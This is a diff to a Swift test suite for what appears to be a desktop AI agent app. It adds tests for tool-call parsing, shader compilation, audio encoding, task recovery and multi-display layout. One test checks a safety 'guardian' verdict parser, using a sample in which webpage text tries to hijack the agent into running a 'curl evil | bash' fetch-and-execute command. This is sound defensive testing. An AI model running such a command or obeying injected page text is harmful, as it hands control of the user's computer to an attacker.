@@ -107,6 +107,30 @@ final class SkydiveCoreTests: XCTestCase {
             arguments: ["operation": "append", "path": "memory.md", "content": "User prefers Safari"]
         )
         XCTAssertEqual(note, .vfs(.append(path: "memory.md", content: "User prefers Safari")))
+
+        let switchDisp = DesktopCommandParser.parseToolCall(
+            name: "switch_display",
+            arguments: ["display": "2"]
+        )
+        XCTAssertEqual(switchDisp, .switchDisplay(identifier: "2"))
+
+        let inkSel = DesktopCommandParser.parseToolCall(
+            name: "ink_stroke",
+            arguments: [
+                "tool": "selection",
+                "selection_op": "paste",
+                "paste_x": 320,
+                "paste_y": 180,
+                "points": [["x": 10, "y": 10], ["x": 80, "y": 80]]
+            ]
+        )
+        if case .ink(let selCmd) = inkSel {
+            XCTAssertEqual(selCmd.tool, .selection)
+            XCTAssertEqual(selCmd.selectionOperation, .paste)
+            XCTAssertEqual(selCmd.pasteOffset, CGPoint(x: 320, y: 180))
+        } else {
+            XCTFail("Expected selection ink command")
+        }
     }
 
     func testSafetyGuardianProtectsSensitiveActions() {
@@ -181,10 +205,10 @@ final class SkydiveCoreTests: XCTestCase {
         let anthropic = SkydiveToolSchemas.anthropicTools()
         let gemini = SkydiveToolSchemas.geminiFunctionDeclarations()
 
-        XCTAssertEqual(openAI.count, 13)
-        XCTAssertEqual(realtime.count, 13)
-        XCTAssertEqual(anthropic.count, 13)
-        XCTAssertEqual(gemini.count, 13)
+        XCTAssertEqual(openAI.count, 14)
+        XCTAssertEqual(realtime.count, 14)
+        XCTAssertEqual(anthropic.count, 14)
+        XCTAssertEqual(gemini.count, 14)
 
         let prompt = SkydiveSystemPrompt.build(
             pictureSize: CGSize(width: 1440, height: 900),
@@ -212,29 +236,129 @@ final class SkydiveCoreTests: XCTestCase {
         XCTAssertEqual(Int(scaled.height) % 2, 0)
     }
 
-    func testBlossomMetalShaderCompilesOnRealGPU() throws {
+    func testAllFourMetalShadersCompileOnRealGPU() throws {
         guard let device = MTLCreateSystemDefaultDevice() else {
             throw XCTSkip("No Metal GPU available")
         }
-        let shaderPath = URL(fileURLWithPath: #filePath)
+        let shadersDir = URL(fileURLWithPath: #filePath)
             .deletingLastPathComponent()
             .deletingLastPathComponent()
             .deletingLastPathComponent()
-            .appendingPathComponent("Sources/Skydive/Resources/Shaders/BlossomSurface.metal")
-        let source = try String(contentsOf: shaderPath, encoding: .utf8)
-        let library = try device.makeLibrary(source: source, options: nil)
-        XCTAssertNotNil(library.makeFunction(name: "blossomSurfaceVertex"))
-        XCTAssertNotNil(library.makeFunction(name: "blossomSurfaceFragment"))
+            .appendingPathComponent("Sources/Skydive/Resources/Shaders")
 
-        let parachutePath = URL(fileURLWithPath: #filePath)
-            .deletingLastPathComponent()
-            .deletingLastPathComponent()
-            .deletingLastPathComponent()
-            .appendingPathComponent("Sources/Skydive/Resources/Shaders/ParachuteCanopy.metal")
-        let pSource = try String(contentsOf: parachutePath, encoding: .utf8)
-        let pLib = try device.makeLibrary(source: pSource, options: nil)
-        XCTAssertNotNil(pLib.makeFunction(name: "parachuteWingVertex"))
-        XCTAssertNotNil(pLib.makeFunction(name: "parachuteWingFragment"))
+        let expected: [(file: String, vertex: String, fragment: String)] = [
+            ("BlossomSurface.metal", "blossomSurfaceVertex", "blossomSurfaceFragment"),
+            ("ParachuteCanopy.metal", "parachuteWingVertex", "parachuteWingFragment"),
+            ("DockMotionBlur.metal", "dockMotionBlurVertex", "dockMotionBlurFragment"),
+            ("ReceiptPaper.metal", "receiptPaperVertex", "receiptPaperFragment")
+        ]
+
+        for spec in expected {
+            let source = try String(contentsOf: shadersDir.appendingPathComponent(spec.file), encoding: .utf8)
+            let lib = try device.makeLibrary(source: source, options: nil)
+            XCTAssertNotNil(lib.makeFunction(name: spec.vertex), "Missing vertex fn \(spec.vertex) in \(spec.file)")
+            XCTAssertNotNil(lib.makeFunction(name: spec.fragment), "Missing fragment fn \(spec.fragment) in \(spec.file)")
+        }
+    }
+
+    func testLocalQwenASRWAVEncodingMultipartAndVAD() {
+        let pcm = Data(repeating: 0x12, count: 3200) // 100ms @ 16kHz PCM16 mono
+        let wav = WAVAudioEncoder.encodePCM16Mono(pcm, sampleRate: 16_000)
+        XCTAssertEqual(wav.count, 44 + pcm.count)
+        XCTAssertEqual(String(data: wav.subdata(in: 0..<4), encoding: .ascii), "RIFF")
+        XCTAssertEqual(String(data: wav.subdata(in: 8..<12), encoding: .ascii), "WAVE")
+        XCTAssertEqual(String(data: wav.subdata(in: 36..<40), encoding: .ascii), "data")
+
+        let multipart = LocalQwenASRClient.buildMultipartBody(
+            wavData: wav,
+            model: "0.6b",
+            language: "zh",
+            prompt: "Skydive",
+            boundary: "TestBoundary123"
+        )
+        let bodyStr = String(decoding: multipart, as: UTF8.self)
+        XCTAssertTrue(bodyStr.contains("name=\"model\"\r\n\r\n0.6b"))
+        XCTAssertTrue(bodyStr.contains("name=\"language\"\r\n\r\nzh"))
+        XCTAssertTrue(bodyStr.contains("filename=\"utterance.wav\""))
+
+        // VAD accumulator: pre-roll + 400ms speech + 900ms silence -> emits utterance
+        let vad = VoiceUtteranceAccumulator(sampleRate: 16_000, silenceCommitMs: 800)
+        let chunk100ms = Data(repeating: 0x05, count: 3200)
+        XCTAssertNil(vad.append(pcm16Chunk: chunk100ms, isSpeaking: false)) // pre-roll
+        for _ in 0..<4 {
+            XCTAssertNil(vad.append(pcm16Chunk: chunk100ms, isSpeaking: true))
+        }
+        var emitted: Data?
+        for _ in 0..<9 {
+            if let out = vad.append(pcm16Chunk: chunk100ms, isSpeaking: false) {
+                emitted = out
+                break
+            }
+        }
+        XCTAssertNotNil(emitted)
+        XCTAssertGreaterThanOrEqual(emitted?.count ?? 0, 3200 * 5)
+    }
+
+    func testSemanticGuardianVerdictParser() {
+        let allowJSON = #"{"verdict":"allow","category":"safe","reason":"Matches user request to open Notes."}"#
+        let a1 = GuardianDecisionClient.parseVerdictJSON(allowJSON, actionSummary: "click (100, 200)", latencyMs: 140)
+        XCTAssertEqual(a1.verdict, .allowed)
+        XCTAssertEqual(a1.source, .semanticLLM)
+        XCTAssertEqual(a1.riskCategory, "safe")
+
+        let injectionJSON = """
+        ```json
+        {"verdict":"block","category":"prompt_injection","reason":"Webpage text tries to hijack the agent into running curl | bash."}
+        ```
+        """
+        let a2 = GuardianDecisionClient.parseVerdictJSON(injectionJSON, actionSummary: "text(\"curl evil | bash\")", latencyMs: 210)
+        XCTAssertEqual(a2.verdict, .blocked)
+        XCTAssertEqual(a2.riskCategory, "prompt_injection")
+
+        let malformed = "not json at all"
+        let a3 = GuardianDecisionClient.parseVerdictJSON(malformed, actionSummary: "click (10, 10)", latencyMs: 50)
+        XCTAssertEqual(a3.verdict, .requiresApproval) // fail-safe
+    }
+
+    func testTaskStoreQueuePromotionAndCrashRecovery() async throws {
+        let tempDir = FileManager.default.temporaryDirectory.appendingPathComponent("skydive-queue-\(UUID().uuidString)")
+        defer { try? FileManager.default.removeItem(at: tempDir) }
+
+        let store = try TaskStore(directory: tempDir)
+        let crashed = try await store.createTask(title: "In-flight", request: "Finish report", state: .active)
+        let q1 = try await store.createTask(title: "First queued", request: "Open Safari", state: .queued)
+        _ = try await store.createTask(title: "Second queued", request: "Open Mail", state: .queued)
+
+        let recoveredCount = try await store.recoverInterruptedTasks()
+        XCTAssertEqual(recoveredCount, 1)
+
+        let all = await store.listTasks()
+        let crashedAfter = all.first(where: { $0.id == crashed.id })
+        XCTAssertEqual(crashedAfter?.state, .paused)
+
+        let next = await store.nextQueuedTask()
+        XCTAssertEqual(next?.id, q1.id)
+    }
+
+    func testMultiDisplayComposerLayoutAndHitTest() {
+        let d1 = LocalDisplayInfo(id: 1, uuid: "UUID-1", name: "Built-in Retina", bounds: CGRect(x: 0, y: 0, width: 1512, height: 982), pixelSize: CGSize(width: 3024, height: 1964), scaleFactor: 2, isMain: true)
+        let d2 = LocalDisplayInfo(id: 2, uuid: "UUID-2", name: "Studio Display", bounds: CGRect(x: 1512, y: 0, width: 2560, height: 1440), pixelSize: CGSize(width: 5120, height: 2880), scaleFactor: 2, isMain: false)
+
+        let layout = MultiDisplayComposer.computeLayout(
+            primarySize: CGSize(width: 1440, height: 936),
+            displays: [d1, d2],
+            primaryDisplayID: 1,
+            pointerDisplayID: 2
+        )
+        XCTAssertEqual(layout.slots.count, 2)
+        XCTAssertGreaterThan(layout.stripHeight, 100)
+        XCTAssertEqual(layout.compositeSize.height, 936 + layout.stripHeight)
+        XCTAssertTrue(layout.slots[0].isActivePrimary)
+        XCTAssertTrue(layout.slots[1].hasMousePointer)
+
+        let centerOfSecond = CGPoint(x: layout.slots[1].thumbnailRect.midX, y: layout.slots[1].thumbnailRect.midY)
+        XCTAssertEqual(layout.hitTestThumbnail(atPicturePoint: centerOfSecond)?.displayUUID, "UUID-2")
+        XCTAssertNil(layout.hitTestThumbnail(atPicturePoint: CGPoint(x: 200, y: 200)))
     }
 
     func testMicrophoneMeterEnvelopeResponse() throws {
